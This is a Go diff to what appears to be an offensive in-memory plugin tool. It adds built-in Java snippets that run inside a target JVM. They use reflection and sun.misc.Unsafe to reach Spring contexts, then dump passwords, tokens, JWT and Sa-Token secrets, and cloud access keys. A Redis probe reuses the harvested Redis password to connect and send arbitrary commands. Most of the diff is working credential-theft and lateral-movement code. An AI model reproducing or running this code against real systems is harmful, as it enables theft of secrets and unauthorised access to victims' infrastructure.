@@ -495,8 +495,9 @@ func (s *Service) ImportJavaScriptedPluginsWithOptions(ctx context.Context, acto
 }
 
 const (
-	builtinJavaScriptedPluginsSeedKey = "java_scripted_plugins.builtins_v1"
-	builtinJavaScriptedPluginStamp    = "2026-01-01T00:00:00Z"
+	builtinJavaScriptedPluginsSeedKeyV1 = "java_scripted_plugins.builtins_v1"
+	builtinJavaScriptedPluginsSeedKey   = "java_scripted_plugins.builtins_v2"
+	builtinJavaScriptedPluginStamp      = "2026-01-01T00:00:00Z"
 )
 
 func builtinJavaScriptedPlugins() []JavaScriptedPluginInput {
@@ -717,7 +718,7 @@ return sb.toString();`,
 		{
 			ID:          "recipe_spring_env_reader",
 			Name:        "Spring Properties Reader",
-			Description: "Read plaintext Spring Environment PropertySources with optional keyword filter.",
+			Description: "Read plaintext Spring Environment PropertySources (including embedded SpringApplicationShutdownHook contexts) with optional keyword filter.",
 			ParentSpec:  tccl,
 			ArgsSchema: []JavaScriptedPluginArg{
 				{
@@ -730,6 +731,7 @@ return sb.toString();`,
 			CreatedAt: builtinJavaScriptedPluginStamp,
 			Source: `import java.lang.reflect.Field;
 import java.lang.reflect.Method;
+import java.util.Collection;
 import java.util.Iterator;
 import java.util.LinkedHashSet;
 import java.util.Map;
@@ -740,6 +742,47 @@ String needle = filter != null ? filter.trim().toLowerCase() : "";
 StringBuilder sb = new StringBuilder();
 Set<Object> envs = new LinkedHashSet<Object>();
 
+// 1. Embedded Spring Boot via ApplicationShutdownHooks (SpringApplicationShutdownHook)
+try {
+    Class<?> ashCls = Class.forName("java.lang.ApplicationShutdownHooks", false, null);
+    Field hooksField = ashCls.getDeclaredField("hooks");
+    Object hooksObj = null;
+    try {
+        hooksField.setAccessible(true);
+        hooksObj = hooksField.get(null);
+    } catch (Throwable denied) {
+        Class<?> uc = Class.forName("sun.misc.Unsafe", false, null);
+        Field uf = uc.getDeclaredField("theUnsafe");
+        uf.setAccessible(true);
+        Object u = uf.get(null);
+        Object base = uc.getMethod("staticFieldBase", Field.class).invoke(u, hooksField);
+        Object off = uc.getMethod("staticFieldOffset", Field.class).invoke(u, hooksField);
+        hooksObj = uc.getMethod("getObject", Object.class, long.class).invoke(u, base, off);
+    }
+    if (hooksObj instanceof Map) {
+        for (Object hook : ((Map<?, ?>) hooksObj).keySet()) {
+            if (hook == null || !hook.getClass().getName().contains("SpringApplicationShutdownHook")) continue;
+            for (String fieldName : new String[]{"contexts", "closedContexts"}) {
+                try {
+                    Field cf = hook.getClass().getDeclaredField(fieldName);
+                    cf.setAccessible(true);
+                    Object col = cf.get(hook);
+                    if (col instanceof Collection) {
+                        for (Object ac : (Collection<?>) col) {
+                            if (ac == null) continue;
+                            try {
+                                Object env = ac.getClass().getMethod("getEnvironment").invoke(ac);
+                                if (env != null) envs.add(env);
+                            } catch (Throwable ignored) {}
+                        }
+                    }
+                } catch (Throwable ignored) {}
+            }
+        }
+    }
+} catch (Throwable ignored) {}
+
+// 2. RequestContextHolder ServletContext ApplicationContext
 try {
     Class<?> holderCls = Class.forName("org.springframework.web.context.request.RequestContextHolder");
     Object attrs = holderCls.getMethod("getRequestAttributes").invoke(null);
@@ -760,6 +803,24 @@ try {
     }
 } catch (Throwable ignored) {}
 
+// 3. ContextLoader.currentContext across Thread ClassLoaders
+try {
+    for (Thread th : Thread.getAllStackTraces().keySet()) {
+        ClassLoader cl = th.getContextClassLoader();
+        if (cl == null) continue;
+        try {
+            Class<?> clCls = Class.forName("org.springframework.web.context.ContextLoader", false, cl);
+            Field f = clCls.getDeclaredField("currentContext");
+            f.setAccessible(true);
+            Object ac = f.get(null);
+            if (ac != null) {
+                Object env = ac.getClass().getMethod("getEnvironment").invoke(ac);
+                if (env != null) envs.add(env);
+            }
+        } catch (Throwable ignored) {}
+    }
+} catch (Throwable ignored) {}
+
 try {
     Class<?> liveCls = Class.forName("org.springframework.boot.admin.SpringApplicationAdminMXBeanRegistrar");
     if (liveCls != null) {
@@ -768,7 +829,7 @@ try {
 } catch (Throwable ignored) {}
 
 if (envs.isEmpty()) {
-    sb.append("=== Spring Environment not bound to current request; dumping matching JVM properties & env ===\n");
+    sb.append("=== Spring Environment not bound to current request or shutdown hook; dumping matching JVM properties & env ===\n");
     for (Map.Entry<Object, Object> e : System.getProperties().entrySet()) {
         String k = String.valueOf(e.getKey());
         String v = String.valueOf(e.getValue());
@@ -798,6 +859,9 @@ if (envs.isEmpty()) {
                     for (int i = 0; i < propNames.length; i++) {
                         String key = propNames[i];
                         Object val = ps.getClass().getMethod("getProperty", String.class).invoke(ps, key);
+                        if (val != null && val.getClass().getName().contains("OriginTrackedValue")) {
+                            try { val = val.getClass().getMethod("getValue").invoke(val); } catch (Throwable ignored) {}
+                        }
                         String valStr = String.valueOf(val);
                         if (needle.length() == 0 || key.toLowerCase().contains(needle) || valStr.toLowerCase().contains(needle)) {
                             psBuf.append("  ").append(key).append(" = ").append(valStr).append("\n");
@@ -972,19 +1036,294 @@ for (int k = 0; k < show; k++) {
 System.out.print(sb.toString());
 return sb.toString();`,
 		},
+		{
+			ID:          "recipe_memory_secrets_quick",
+			Name:        "In-Memory Secrets Quick Scan",
+			Description: "Quickly dump plaintext Spring Env, Cloud AK/SK, JWT/Sa-Token/OAuth2, Redis, and active sessions.",
+			ParentSpec:  tccl,
+			ArgsSchema: []JavaScriptedPluginArg{
+				{
+					Key:     "filter",
+					Label:   "Filter",
+					Type:    "string",
+					Default: "",
+				},
+			},
+			CreatedAt: builtinJavaScriptedPluginStamp,
+			Source: `import java.lang.reflect.Field;
+import java.lang.reflect.Method;
+import java.util.Collection;
+import java.util.LinkedHashSet;
+import java.util.Map;
+import java.util.Set;
+
+String filter = params.get("filter");
+String needle = filter != null ? filter.trim().toLowerCase() : "";
+StringBuilder sb = new StringBuilder();
+Set<Object> contexts = new LinkedHashSet<Object>();
+
+try {
+    Class<?> ashCls = Class.forName("java.lang.ApplicationShutdownHooks", false, null);
+    Field hf = ashCls.getDeclaredField("hooks");
+    Object hooksObj = null;
+    try {
+        hf.setAccessible(true);
+        hooksObj = hf.get(null);
+    } catch (Throwable denied) {
+        Class<?> uc = Class.forName("sun.misc.Unsafe", false, null);
+        Field uf = uc.getDeclaredField("theUnsafe");
+        uf.setAccessible(true);
+        Object u = uf.get(null);
+        Object base = uc.getMethod("staticFieldBase", Field.class).invoke(u, hf);
+        Object off = uc.getMethod("staticFieldOffset", Field.class).invoke(u, hf);
+        hooksObj = uc.getMethod("getObject", Object.class, long.class).invoke(u, base, off);
+    }
+    if (hooksObj instanceof Map) {
+        for (Object hook : ((Map<?, ?>) hooksObj).keySet()) {
+            if (hook == null || !hook.getClass().getName().contains("SpringApplicationShutdownHook")) continue;
+            for (String fn : new String[]{"contexts", "closedContexts"}) {
+                try {
+                    Field cf = hook.getClass().getDeclaredField(fn);
+                    cf.setAccessible(true);
+                    Object col = cf.get(hook);
+                    if (col instanceof Collection) contexts.addAll((Collection<?>) col);
+                } catch (Throwable ignored) {}
+            }
+        }
+    }
+} catch (Throwable ignored) {}
+
+sb.append("=== Embedded Spring Contexts: ").append(contexts.size()).append(" ===\n");
+for (Object ac : contexts) {
+    try {
+        Object env = ac.getClass().getMethod("getEnvironment").invoke(ac);
+        Object sources = env.getClass().getMethod("getPropertySources").invoke(env);
+        for (Object ps : (Iterable<?>) sources) {
+            String psName = String.valueOf(ps.getClass().getMethod("getName").invoke(ps));
+            try {
+                String[] propNames = (String[]) ps.getClass().getMethod("getPropertyNames").invoke(ps);
+                for (String key : propNames) {
+                    String kl = key.toLowerCase();
+                    if (kl.contains("password") || kl.contains("secret") || kl.contains("token")
+                            || kl.contains("access") || kl.contains("redis") || kl.contains("jwt")
+                            || kl.contains("nacos") || kl.contains("apollo") || kl.contains("consul")
+                            || (needle.length() > 0 && kl.contains(needle))) {
+                        Object val = ps.getClass().getMethod("getProperty", String.class).invoke(ps, key);
+                        if (val != null && val.getClass().getName().contains("OriginTrackedValue")) {
+                            try { val = val.getClass().getMethod("getValue").invoke(val); } catch (Throwable ignored) {}
+                        }
+                        sb.append("  [").append(psName).append("] ").append(key).append(" = ").append(val).append("\n");
+                    }
+                }
+            } catch (Throwable ignored) {}
+        }
+    } catch (Throwable ignored) {}
+}
+
+sb.append("\n=== Cloud & Credential Environment Variables ===\n");
+for (Map.Entry<String, String> e : System.getenv().entrySet()) {
+    String kl = e.getKey().toLowerCase();
+    if (kl.contains("aws_") || kl.contains("alibaba") || kl.contains("aliyun")
+            || kl.contains("tencent") || kl.contains("huawei") || kl.contains("minio")
+            || kl.contains("redis") || kl.contains("secret") || kl.contains("token")
+            || kl.contains("password") || (needle.length() > 0 && kl.contains(needle))) {
+        sb.append("  [env] ").append(e.getKey()).append(" = ").append(e.getValue()).append("\n");
+    }
+}
+
+sb.append("\n=== Sa-Token Static Config ===\n");
+for (Thread th : Thread.getAllStackTraces().keySet()) {
+    ClassLoader cl = th.getContextClassLoader();
+    if (cl == null) continue;
+    try {
+        Class<?> sm = Class.forName("cn.dev33.satoken.SaManager", false, cl);
+        Object cfg = sm.getMethod("getConfig").invoke(null);
+        if (cfg != null) {
+            Method getJwt = cfg.getClass().getMethod("getJwtSecretKey");
+            Method getTok = cfg.getClass().getMethod("getTokenName");
+            sb.append("  tokenName=").append(getTok.invoke(cfg)).append(" jwtSecretKey=").append(getJwt.invoke(cfg)).append("\n");
+            break;
+        }
+    } catch (Throwable ignored) {}
+}
+
+System.out.print(sb.toString());
+return sb.toString();`,
+		},
+		{
+			ID:          "recipe_redis_probe",
+			Name:        "Redis Client & RESP2 Probe",
+			Description: "Inspect in-memory Redis clients/configs and execute an optional PING/INFO/DBSIZE/GET probe.",
+			ParentSpec:  tccl,
+			ArgsSchema: []JavaScriptedPluginArg{
+				{
+					Key:     "host",
+					Label:   "Host",
+					Type:    "string",
+					Default: "",
+				},
+				{
+					Key:     "port",
+					Label:   "Port",
+					Type:    "number",
+					Default: "6379",
+				},
+				{
+					Key:     "password",
+					Label:   "Password",
+					Type:    "string",
+					Default: "",
+				},
+				{
+					Key:     "command",
+					Label:   "Command",
+					Type:    "string",
+					Default: "PING",
+				},
+			},
+			CreatedAt: builtinJavaScriptedPluginStamp,
+			Source: `import java.io.BufferedInputStream;
+import java.io.ByteArrayOutputStream;
+import java.io.InputStream;
+import java.io.OutputStream;
+import java.lang.reflect.Field;
+import java.net.InetSocketAddress;
+import java.net.Socket;
+import java.util.Collection;
+import java.util.LinkedHashSet;
+import java.util.Map;
+import java.util.Set;
+
+String host = params.get("host");
+String portStr = params.get("port");
+String password = params.get("password");
+String cmd = params.get("command");
+if (cmd == null || cmd.trim().length() == 0) cmd = "PING";
+cmd = cmd.trim();
+int port = 6379;
+try {
+    if (portStr != null && portStr.trim().length() > 0) port = Integer.parseInt(portStr.trim());
+} catch (Throwable ignored) {}
+
+StringBuilder sb = new StringBuilder();
+Set<Object> contexts = new LinkedHashSet<Object>();
+try {
+    Class<?> ashCls = Class.forName("java.lang.ApplicationShutdownHooks", false, null);
+    Field hf = ashCls.getDeclaredField("hooks");
+    Object hooksObj = null;
+    try {
+        hf.setAccessible(true);
+        hooksObj = hf.get(null);
+    } catch (Throwable denied) {
+        Class<?> uc = Class.forName("sun.misc.Unsafe", false, null);
+        Field uf = uc.getDeclaredField("theUnsafe");
+        uf.setAccessible(true);
+        Object u = uf.get(null);
+        Object base = uc.getMethod("staticFieldBase", Field.class).invoke(u, hf);
+        Object off = uc.getMethod("staticFieldOffset", Field.class).invoke(u, hf);
+        hooksObj = uc.getMethod("getObject", Object.class, long.class).invoke(u, base, off);
+    }
+    if (hooksObj instanceof Map) {
+        for (Object hook : ((Map<?, ?>) hooksObj).keySet()) {
+            if (hook == null || !hook.getClass().getName().contains("SpringApplicationShutdownHook")) continue;
+            Field cf = hook.getClass().getDeclaredField("contexts");
+            cf.setAccessible(true);
+            Object col = cf.get(hook);
+            if (col instanceof Collection) contexts.addAll((Collection<?>) col);
+        }
+    }
+} catch (Throwable ignored) {}
+
+sb.append("=== Discovered Redis Beans & Config ===\n");
+for (Object ac : contexts) {
+    try {
+        Object env = ac.getClass().getMethod("getEnvironment").invoke(ac);
+        if ((host == null || host.trim().length() == 0)) {
+            Object h = env.getClass().getMethod("getProperty", String.class).invoke(env, "spring.data.redis.host");
+            if (h == null) h = env.getClass().getMethod("getProperty", String.class).invoke(env, "spring.redis.host");
+            if (h != null) host = String.valueOf(h);
+        }
+        if (password == null || password.length() == 0) {
+            Object p = env.getClass().getMethod("getProperty", String.class).invoke(env, "spring.data.redis.password");
+            if (p == null) p = env.getClass().getMethod("getProperty", String.class).invoke(env, "spring.redis.password");
+            if (p != null) password = String.valueOf(p);
+        }
+        Object bf = ac.getClass().getMethod("getBeanFactory").invoke(ac);
+        Field sf = bf.getClass().getDeclaredField("singletonObjects");
+        sf.setAccessible(true);
+        Map<?, ?> singletons = (Map<?, ?>) sf.get(bf);
+        for (Map.Entry<?, ?> be : singletons.entrySet()) {
+            Object bv = be.getValue();
+            if (bv == null) continue;
+            String cn = bv.getClass().getName();
+            if (cn.contains("Redis") || cn.contains("Jedis") || cn.contains("Redisson")) {
+                sb.append("  [bean] ").append(be.getKey()).append(" -> ").append(cn).append("\n");
+            }
+        }
+    } catch (Throwable ignored) {}
+}
+
+if (host != null && host.trim().length() > 0) {
+    sb.append("\n=== RESP2 Probe: ").append(host.trim()).append(":").append(port).append(" ===\n");
+    Socket sock = new Socket();
+    try {
+        sock.connect(new InetSocketAddress(host.trim(), port), 4000);
+        sock.setSoTimeout(4000);
+        OutputStream os = sock.getOutputStream();
+        BufferedInputStream bis = new BufferedInputStream(sock.getInputStream());
+        if (password != null && password.length() > 0) {
+            byte[] pb = password.getBytes("UTF-8");
+            String auth = "*2\r\n$4\r\nAUTH\r\n$" + pb.length + "\r\n";
+            os.write(auth.getBytes("UTF-8"));
+            os.write(pb);
+            os.write("\r\n".getBytes("UTF-8"));
+            os.flush();
+            ByteArrayOutputStream lb = new ByteArrayOutputStream();
+            int b;
+            while ((b = bis.read()) != -1 && b != '\n') lb.write(b);
+            sb.append("  AUTH: ").append(lb.toString("UTF-8").trim()).append("\n");
+        }
+        String[] parts = cmd.split("\\s+");
+        ByteArrayOutputStream req = new ByteArrayOutputStream();
+        req.write(("*" + parts.length + "\r\n").getBytes("UTF-8"));
+        for (String p : parts) {
+            byte[] pb = p.getBytes("UTF-8");
+            req.write(("$" + pb.length + "\r\n").getBytes("UTF-8"));
+            req.write(pb);
+            req.write("\r\n".getBytes("UTF-8"));
+        }
+        os.write(req.toByteArray());
+        os.flush();
+        byte[] buf = new byte[4096];
+        int n = bis.read(buf);
+        if (n > 0) {
+            sb.append("  REPLY: ").append(new String(buf, 0, n, "UTF-8").trim()).append("\n");
+        }
+    } finally {
+        sock.close();
+    }
+}
+System.out.print(sb.toString());
+return sb.toString();`,
+		},
 	}
 }
 
 func (s *Service) ensureBuiltinJavaScriptedPlugins(ctx context.Context) error {
-	seeded, err := s.store.GetAppSetting(ctx, builtinJavaScriptedPluginsSeedKey)
+	seededV2, err := s.store.GetAppSetting(ctx, builtinJavaScriptedPluginsSeedKey)
 	if err != nil {
 		return err
 	}
-	if strings.TrimSpace(seeded) == "1" {
+	if strings.TrimSpace(seededV2) == "1" {
 		return nil
+	}
+	seededV1, err := s.store.GetAppSetting(ctx, builtinJavaScriptedPluginsSeedKeyV1)
+	if err != nil {
+		return err
 	}
 	builtins := builtinJavaScriptedPlugins()
 	records := make([]store.JavaScriptedPluginRecord, 0, len(builtins))
+	var springEnvRec *store.JavaScriptedPluginRecord
 	for _, item := range builtins {
 		rec, _, nerr := normalizeJavaScriptedPluginInput(item, item.ID)
 		if nerr != nil {
@@ -992,9 +1331,29 @@ func (s *Service) ensureBuiltinJavaScriptedPlugins(ctx context.Context) error {
 		}
 		rec.CreatedAt = builtinJavaScriptedPluginStamp
 		rec.UpdatedAt = builtinJavaScriptedPluginStamp
+		if rec.ID == "recipe_spring_env_reader" {
+			copied := rec
+			springEnvRec = &copied
+		}
+		if strings.TrimSpace(seededV1) == "1" {
+			if rec.ID != "recipe_memory_secrets_quick" && rec.ID != "recipe_redis_probe" {
+				continue
+			}
+		}
 		records = append(records, rec)
 	}
-	if _, _, err := s.store.ImportJavaScriptedPlugins(ctx, records); err != nil {
+	if len(records) > 0 {
+		if _, _, err := s.store.ImportJavaScriptedPlugins(ctx, records); err != nil {
+			return err
+		}
+	}
+	if strings.TrimSpace(seededV1) == "1" && springEnvRec != nil {
+		existing, gerr := s.store.GetJavaScriptedPlugin(ctx, springEnvRec.ID)
+		if gerr == nil && existing != nil && existing.UpdatedAt == builtinJavaScriptedPluginStamp {
+			_ = s.store.UpdateJavaScriptedPlugin(ctx, *springEnvRec)
+		}
+	}
+	if err := s.store.SetAppSetting(ctx, builtinJavaScriptedPluginsSeedKeyV1, "1"); err != nil {
 		return err
 	}
 	return s.store.SetAppSetting(ctx, builtinJavaScriptedPluginsSeedKey, "1")
